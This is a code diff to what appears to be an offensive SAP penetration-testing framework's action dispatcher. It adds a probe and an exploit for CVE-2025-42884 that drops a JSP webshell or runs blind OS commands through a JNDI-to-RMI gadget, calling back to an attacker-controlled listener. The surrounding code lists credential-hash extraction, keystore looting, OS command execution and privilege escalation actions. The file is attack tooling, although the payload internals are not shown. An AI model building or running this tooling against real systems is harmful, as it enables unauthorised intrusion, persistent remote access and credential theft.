@@ -35,10 +35,10 @@ Supported actions:
     # ICMAD (CVE-2022-22536)
     check_cve_22536, icmad_acl_bypass, icmad_heapdump_pull,
     # Java vuln checks + data extraction
-    check_cve_31324, java_secstore, extract_java_hashes,
+    check_cve_31324, check_cve_42884, java_secstore, extract_java_hashes,
     read_java_destinations, download_java_table, impact_assess_java,
     # Java exploitation (--confirm)
-    exploit_cve_31324, create_user_java,
+    exploit_cve_31324, exploit_cve_42884, create_user_java,
     # OS execution
     exec_command, sapcontrol_osexecute,
     # Linux + Windows LPE
@@ -339,8 +339,18 @@ def _map_step(step: dict) -> tuple:
         return ("POST", f"/api/node/{target}/check_cve_2020_6287",
                 {}, True)
 
+    if action == "check_cve_42884":
+        # Non-destructive CVE-2025-42884 probe (EP PCM admin WS unauth JNDI
+        # injection — SAP Note 3660969).  Java-only; WSDL fetch + JNDI timing
+        # oracle, no serialized object sent.
+        return ("POST", f"/api/node/{target}/check_cve_2025_42884",
+                {}, True)
+
     if action == "check_all_cve_31324":
         return ("POST", "/api/actions/check_all_cve_31324", {}, True)
+
+    if action == "check_all_cve_42884":
+        return ("POST", "/api/actions/check_all_cve_42884", {}, True)
 
     if action == "java_secstore":
         return ("POST", f"/api/node/{target}/java_secstore", {}, True)
@@ -380,6 +390,30 @@ def _map_step(step: dict) -> tuple:
                                  "`command`")
             payload["command"] = cmd
         return ("POST", f"/api/node/{target}/exploit_cve_2025_31324",
+                payload, True)
+
+    if action == "exploit_cve_42884":
+        # CVE-2025-42884 (EP PCM JNDI → RMI).  Destructive — needs --confirm.
+        #   mode: "dropshell" (default) writes + verifies a JSP webshell so
+        #         the OS Console / File Browser / Create-User paths get
+        #         CAPTURED output (Windows targets only); "command" fires one
+        #         blind OS command via the JNDI→RMI gadget (no stdout unless a
+        #         webshell is already dropped).
+        #   Optional: command (mode=command), listener_host, listener_port
+        #             (attacker JRMP endpoint the target dials back to).
+        mode = (step.get("mode") or "dropshell").strip().lower()
+        payload = {"mode": mode}
+        if mode == "command":
+            cmd = (step.get("command") or "").strip()
+            if not cmd:
+                raise ValueError("exploit_cve_42884 mode=command requires "
+                                 "`command`")
+            payload["command"] = cmd
+        if step.get("listener_host"):
+            payload["listener_host"] = str(step["listener_host"]).strip()
+        if step.get("listener_port"):
+            payload["listener_port"] = step["listener_port"]
+        return ("POST", f"/api/node/{target}/exploit_cve_2025_42884",
                 payload, True)
 
     if action == "create_user_java":
@@ -1485,6 +1519,7 @@ def _read_token(value: str) -> str:
 # exploitation stage.
 DESTRUCTIVE_ACTIONS = {
     "exploit_cve_31324",
+    "exploit_cve_42884",      # drops + verifies a JSP webshell (mode=dropshell)
     "create_user_java",
     "scc_extract_keystore",   # pulls full backup + writes crown-jewels loot
     "harvest_scc",            # writes files to /tmp on target host
@@ -1551,8 +1586,10 @@ _ACTION_LABELS = {
     "check_gw":               "Checking Gateway SAPXPG",
     "check_ms":               "Checking MS Betrusted",
     "check_cve_31324":        "Checking CVE-2025-31324",
+    "check_cve_42884":        "Checking CVE-2025-42884",
     "check_cve_6287":         "Checking CVE-2020-6287",
     "check_all_cve_31324":    "Sweeping CVE-2025-31324",
+    "check_all_cve_42884":    "Sweeping CVE-2025-42884",
     "check_all_gw":           "Sweeping Gateway SAPXPG",
     "check_all_betrusted":    "Sweeping MS Betrusted",
     "betrusted":              "10KBlaze betrusted",
@@ -1581,6 +1618,7 @@ _ACTION_LABELS = {
     "deep_scan":              "Deep scanning",
     "lpe":                    "Local privilege escalation",
     "exploit_cve_31324":      "Exploiting CVE-2025-31324",
+    "exploit_cve_42884":      "Exploiting CVE-2025-42884",
     "set_saprouter":          "Attaching SAProuter prefix",
     "set_snc_identity":       "Selecting SNC client identity",
     "set_sid":                "Renaming node SID",
